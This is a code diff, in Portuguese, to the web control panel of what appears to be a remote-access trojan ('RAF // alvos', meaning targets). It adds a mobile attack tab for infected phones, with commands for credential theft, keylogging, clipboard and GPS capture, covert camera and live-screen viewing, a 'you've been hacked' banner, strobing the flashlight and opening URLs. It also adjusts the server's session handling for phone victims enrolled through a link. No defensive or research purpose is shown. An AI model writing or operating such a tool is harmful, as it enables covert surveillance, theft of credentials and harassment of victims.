@@ -71,6 +71,13 @@ button:hover{border-color:#38bdf8;color:#38bdf8}
 input[type=text]{flex:1;min-width:200px;background:#080d13;border:1px solid #1d2a38;color:#c9d7e6;padding:9px 11px;font:inherit;border-radius:4px;outline:none}
 input[type=text]:focus{border-color:#38bdf8}
 .pill{font-size:11px;padding:1px 8px;border-radius:99px;background:#152232;color:#5c7285}
+#tabs{display:flex;gap:4px;padding:8px 10px 0;background:#0b1119;border-top:1px solid #1d2a38}
+#tabs .tab{background:#0d161f;border:1px solid #1d2a38;border-bottom:0;color:#5c7285;padding:6px 16px;font:inherit;font-size:11px;letter-spacing:.1em;text-transform:uppercase;border-radius:5px 5px 0 0;cursor:pointer}
+#tabs .tab:hover{color:#9fb3c8;border-color:#38bdf8}
+#tabs .tab.on{background:#0f2231;color:#38bdf8;border-color:#1d2a38}
+#panel{border-top:0}
+#panel.pcview .grp.mob{display:none}
+#panel.mobview .grp:not(.mob){display:none}
 </style></head><body>
 <div id="side">
   <h1>RAF // alvos</h1>
@@ -80,7 +87,8 @@ input[type=text]:focus{border-color:#38bdf8}
 <div id="main">
   <h1 id="title"><span id="who">nenhuma sessão</span><span class="pill" id="state">idle</span></h1>
   <div id="out">selecione uma sessão à esquerda</div>
-  <div id="panel">
+  <div id="tabs"><button type="button" class="tab on" id="tabpc">ataque pc</button><button type="button" class="tab" id="tabmob">ataque mobile</button></div>
+  <div id="panel" class="pcview">
     <div class="grp"><span>recon</span>
       <button data-act="info">info</button>
       <button data-act="ls">ls</button>
@@ -211,6 +219,30 @@ input[type=text]:focus{border-color:#38bdf8}
       <button data-act="getexe">baixar exe</button>
       <button data-act="selfdestruct">autodestruir</button>
     </div>
+    <div class="grp mob"><span>mobile &middot; recon</span>
+      <button data-act="m_info">info</button>
+      <button data-act="m_creds">creds</button>
+      <button data-act="m_keys">keylog</button>
+      <button data-act="m_clip">clipboard</button>
+      <button data-act="m_gps">GPS</button>
+    </div>
+    <div class="grp mob"><span>mobile &middot; ao vivo</span>
+      <button data-act="m_live">tela ao vivo</button>
+      <button data-act="m_shot">screenshot</button>
+      <button data-act="m_cam">c&acirc;mera</button>
+    </div>
+    <div class="grp mob"><span>mobile &middot; ataque</span>
+      <button data-act="m_msg">mensagem</button>
+      <button data-act="m_placa">placa</button>
+      <button data-act="m_placaoff">fechar placa</button>
+      <button data-act="m_vibrate">vibrar</button>
+      <button data-act="m_vibstrong">vibrar forte</button>
+      <button data-act="m_torch">lanterna</button>
+      <button data-act="m_strobe">estrobosc&oacute;pio</button>
+      <button data-act="m_open">abrir URL</button>
+      <button data-act="m_wake">wake</button>
+      <button data-act="m_exit">encerrar</button>
+    </div>
   </div>
   <div id="bar">
     <input id="cmd" type="text" placeholder="comando livre  ·  whoami, dir, ipconfig, tasklist..." autocomplete="off">
@@ -224,6 +256,57 @@ let cur = null, SESSIONS = [], liveTimer = null, liveImg = null, liveWrap = null
 
 const $ = id => document.getElementById(id);
 const out = $('out');
+const CMD_PH = $('cmd').placeholder;
+const CMD_PH_MOB = 'celular: info, screen/tela, screenshot, cam, gps, clip, creds, keylog, msg <txt>, placa <txt> | placa off, vibrate 2000, torch on|off|strobe, open <url>, wake, exit';
+let TAB = 'pc';
+function showTab(t) {
+  const ismob = t === 'mob';
+  TAB = ismob ? 'mob' : 'pc';
+  $('panel').className = ismob ? 'mobview' : 'pcview';
+  $('tabpc').className = 'tab' + (ismob ? '' : ' on');
+  $('tabmob').className = 'tab' + (ismob ? ' on' : '');
+  $('cmd').placeholder = ismob ? CMD_PH_MOB : CMD_PH;
+}
+function mobMode(s) { showTab(s && s.transport === 'celular' ? 'mob' : 'pc'); }
+function bestMobile() {
+  const m = SESSIONS.filter(s => s.transport === 'celular');
+  if (!m.length) return null;
+  m.sort((a, b) => (b.alive ? 1 : 0) - (a.alive ? 1 : 0) || a.seen - b.seen);
+  return m[0];
+}
+function selectSession(id) {
+  const s = SESSIONS.find(x => x.id === id);
+  if (!s) return false;
+  if (liveTimer) liveStop('tela ao vivo: off (sessao trocada)');
+  cur = s.id;
+  mobMode(s);
+  $('who').textContent = s.id + ' - ' + s.user + '@' + s.host;
+  $('state').textContent = s.alive ? 'live' : 'dead';
+  refresh();
+  return true;
+}
+function ensureMob() {
+  const c = cur && SESSIONS.find(x => x.id === cur);
+  if (c && c.transport === 'celular') return true;
+  const m = bestMobile();
+  if (!m) { log('! nenhuma sessao de celular no painel ainda (abra o link /m?k=... no aparelho)', 'err'); return false; }
+  selectSession(m.id);
+  return true;
+}
+function mobExec(op, args, label) {
+  if (!ensureMob()) return;
+  return exec(op, args, label);
+}
+$('tabpc').onclick = () => showTab('pc');
+$('tabmob').onclick = () => {
+  const c = cur && SESSIONS.find(x => x.id === cur);
+  if (!c || c.transport !== 'celular') {
+    const m = bestMobile();
+    if (m) selectSession(m.id);
+    else log('! nenhuma sessao de celular no painel ainda (abra o link /m?k=... no aparelho)', 'err');
+  }
+  showTab('mob');
+};
 
 function log(line, cls) {
   const d = document.createElement('div');
@@ -301,6 +384,7 @@ async function refresh() {
     d.onclick = () => {
       if (liveTimer) liveStop('tela ao vivo: off (sessao trocada)');
       cur = s.id;
+      mobMode(s);
       $('who').textContent = s.id + ' — ' + s.user + '@' + s.host;
       $('state').textContent = s.alive ? 'live' : 'dead';
       refresh();
@@ -413,6 +497,24 @@ function toggleLive() {
 const ask = (msg, def) => { const v = prompt(msg, def || ''); return v === null ? null : v; };
 
 const ACT = {
+  m_info:   () => mobExec('info', {}, 'info (celular)'),
+  m_live:   () => { if (ensureMob()) toggleLive(); },
+  m_shot:   () => mobExec('screenshot', {}, 'screenshot (celular)'),
+  m_cam:    () => mobExec('cam', {}, 'camera (celular)'),
+  m_gps:    () => mobExec('gps', {}, 'gps (celular)'),
+  m_clip:   () => mobExec('clip', {}, 'clipboard (celular)'),
+  m_creds:  () => mobExec('creds', {}, 'creds (celular)'),
+  m_keys:   () => mobExec('keylog', {}, 'keylog (celular)'),
+  m_msg:    () => { const t = ask('mensagem na tela do celular'); if (t) mobExec('msg', {text:t}, 'msg (celular)'); },
+  m_placa:  () => { const t = ask('texto da placa no celular', 'VOCE FOI HACKEADO'); if (t) mobExec('placa', {text:t, seconds:0, bg:'#000000', fg:'#ff2d2d'}, 'placa (celular)'); },
+  m_placaoff: () => mobExec('placa', {action:'off'}, 'fechar placa (celular)'),
+  m_vibrate:() => { const s = ask('vibrar por quantos ms', '1500'); if (s !== null) mobExec('vibrate', {ms: parseInt(s) || 1500}, 'vibrar ' + s + 'ms'); },
+  m_vibstrong:() => mobExec('vibrate', {pattern:[400,150,400,150,400,150,600,150,600,150,600]}, 'vibrar forte (padrao)'),
+  m_torch:  () => { const s = ask('lanterna: on | off', 'on'); if (s) mobExec('torch', {state: s.trim()}, 'lanterna ' + s); },
+  m_strobe: () => { const s = ask('lanterna piscando por quantos segundos', '6'); if (s !== null) mobExec('torch', {state:'strobe', seconds: parseInt(s) || 6}, 'estroboscopio ' + s + 's'); },
+  m_open:   () => { const u = ask('URL para abrir no celular'); if (u) mobExec('open', {url: u}, 'abrir ' + u); },
+  m_wake:   () => mobExec('wake', {}, 'wake (celular)'),
+  m_exit:   () => { if (confirm('encerrar a sessao do celular ' + cur + '? (para a tela/camera no aparelho)')) mobExec('exit', {}, 'encerrar (celular)'); },
   info:     () => exec('sysinfo', {}, 'info'),
   ls:       () => { const p = ask('pasta (vazio = atual)'); if (p !== null) exec('ls', {path: p || null}, 'ls ' + p); },
   pwd:      () => exec('pwd', {}, 'pwd'),
@@ -540,6 +642,7 @@ document.querySelectorAll('[data-act]').forEach(b => {
 function runLine() {
   const txt = $('cmd').value.trim();
   if (!txt) return;
+  if (TAB === 'mob' && !ensureMob()) { $('cmd').value = ''; return; }
   $('cmd').value = '';
   const p = txt.split(/\s+/), v = p[0].toLowerCase(), rest = p.slice(1);
   if (v === 'ls') return exec('ls', {path: rest[0] || null}, txt);
@@ -548,7 +651,7 @@ function runLine() {
   if (v === 'info') return exec('sysinfo', {}, txt);
   if (v === 'ps') return exec('ps', {}, txt);
   if (v === 'screenshot') return exec('screenshot', {}, txt);
-  if (v === 'cam') return exec('cam', {}, txt);
+  if (v === 'cam' || v === 'camera') return exec('cam', {}, txt);
   if (v === 'gps') return exec('gps', {}, txt);
   if (v === 'clip') return exec('clip', {}, txt);
   if (v === 'cred' || v === 'creds') return exec('creds', {}, txt);
@@ -556,7 +659,7 @@ function runLine() {
   if (v === 'torch') return exec('torch', {state: rest[0] || 'on'}, txt);
   if (v === 'wake') return exec('wake', {}, txt);
   if (v === 'open') return exec('open', {url: rest.join(' ')}, txt);
-  if (v === 'screen') return exec('frame', {}, txt);
+  if (v === 'screen' || v === 'tela') return exec('frame', {}, txt);
   if (v === 'keylog') return exec('keylog', {action: rest[0] || 'dump'}, txt);
   if (v === 'placa') return exec('placa', rest[0] === 'off' ? {action:'off'} : {text: rest.join(' ')}, txt);
   if (v === 'msg') return exec('msg', {text: rest.join(' ')}, txt);
@@ -667,9 +770,10 @@ class App:
         sess = self.c2.get(sid) or self.http.get(sid) or self.mobile.get(sid)
         if not sess or not sess.alive:
             return {"ok": False, "out": "session unavailable"}
-        if getattr(sess, "transport", "") in ("http", "celular"):
-            # o agente faz long-poll de 20s: mais de 25s sem contato = sumiu.
+        if getattr(sess, "transport", "") == "http":
+            # o agente PC faz long-poll: mais de 25s sem contato = sumiu.
             # Sem isso o painel enfileirava o comando e travava 5 min a toa.
+            # (o celular fica vivo enquanto a pagina faz poll: sem esse corte curto)
             age = time.time() - getattr(sess, "last_seen", 0)
             if age > 25:
                 return {"ok": False,
